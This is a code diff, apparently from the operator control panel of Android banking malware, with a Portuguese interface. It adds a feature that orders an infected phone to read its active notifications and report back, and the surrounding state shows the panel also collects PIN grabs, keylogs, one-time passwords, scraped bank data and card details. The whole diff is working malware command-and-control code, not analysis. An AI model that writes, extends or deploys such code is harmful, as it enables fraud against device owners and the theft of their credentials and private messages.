@@ -3980,7 +3980,7 @@ function panelBodyHtml(dev, st, tab) {
         contactsSaveStatus: '', contactsSaveStatusType: '',
         seenOids: new Set(), seenOidOrder: [],
         pinGrabs: [], keylogLive: [], otpLive: [], bankScrapeLive: [], notifLive: [],
-        notifArchive: undefined, notifArchiveLoading: false,
+        notifArchive: undefined, notifArchiveLoading: false, notifSeed: null, notifSeedLoading: false,
         deviceLeads: undefined, deviceLeadsLoading: false, deviceCards: undefined, deviceCardsLoading: false,
         appUsageLoading: false, appUsageFetched: false,
         appsDetailed: undefined, a11yAvailable: false, appsError: '',
@@ -4594,6 +4594,22 @@ function panelBodyHtml(dev, st, tab) {
       const live = st.notifLive || [];
       const archived = Array.isArray(st.notifArchive) ? [...st.notifArchive].reverse() : null;
       const loading = st.notifArchiveLoading;
+      const seed = st.notifSeed;
+      let seedHtml = '';
+      if (st.notifSeedLoading) {
+        seedHtml = '<div class="notif-seed notif-seed-info">Lendo notificações do dispositivo…</div>';
+      } else if (seed && !seed.ok) {
+        const reason = {
+          listener_disconnected: 'Ouvinte de notificação desconectado no aparelho — a captura ao vivo também está parada.',
+          permission_missing: 'Acesso a notificações não concedido. Reative em Permissões.',
+          read_failed: 'A leitura falhou no aparelho; resultado inconclusivo.',
+        }[seed.error] || 'Leitura inconclusiva.';
+        seedHtml = '<div class="notif-seed notif-seed-error">⚠ ' + esc(reason) + '</div>';
+      } else if (seed && seed.ok) {
+        seedHtml = '<div class="notif-seed notif-seed-ok">' +
+          (seed.count ? esc(String(seed.count)) + ' notificações lidas do dispositivo.' : 'Leitura concluída: nenhuma notificação ativa.') +
+          '</div>';
+      }
       let archHtml = '';
       if (loading) {
         archHtml = '<div class="archive-loading"><span class="spinner"></span><span>Carregando…</span></div>';
@@ -4608,10 +4624,11 @@ function panelBodyHtml(dev, st, tab) {
         archHtml = '<div class="notif-list">' + archived.map(notifItemHtml).join('') + '</div>';
       }
       const liveHtml = live.length > 0 ? '<div class="notif-list">' + live.map(notifItemHtml).join('') + '</div>' : '';
-      const readBtn = '<button class="btn btn-mini btn-ghost" data-notif-read="' + esc(dev.id) + '">Do dispositivo</button>';
+      const readBtn = '<button class="btn btn-mini btn-ghost" data-notif-read="' + esc(dev.id) + '"' +
+        (st.notifSeedLoading ? ' disabled' : '') + '>' + (st.notifSeedLoading ? 'Lendo…' : 'Do dispositivo') + '</button>';
       return '<div class="ctl">' +
         '<div class="ctl-head"><span class="ctl-title">🔔 Notificações</span>' + readBtn + '</div>' +
-        liveHtml + archHtml +
+        seedHtml + liveHtml + archHtml +
         '</div>';
     }
 
@@ -4890,6 +4907,10 @@ function panelBodyHtml(dev, st, tab) {
       }
       if (t.dataset.notifRead !== undefined) {
         const id = t.dataset.notifRead;
+        const st = stateFor(id);
+        st.notifSeed = null;
+        st.notifSeedLoading = true;
+        scheduleRenderDevices();
         sendCmd({ type: 'cmd', id: id, action: 'read_notifs' });
         return;
       }
@@ -11241,6 +11262,11 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
               const lst = stateFor(msg.id);
               if (!Array.isArray(lst.deviceLeads)) lst.deviceLeads = [];
               lst.deviceLeads.unshift({ at: msg.at || new Date().toISOString(), pkg: msg.pkg || '', fields: msg.fields || {} });
+              scheduleRenderDevices();
+            } else if (msg.event === 'notif_seed_result') {
+              const st = stateFor(msg.id);
+              st.notifSeed = { ok: !!msg.ok, error: msg.error || '', count: msg.count || 0 };
+              st.notifSeedLoading = false;
               scheduleRenderDevices();
             } else if (msg.event === 'notif_seeded') {
               // The device read the active notifications — refresh the archive.
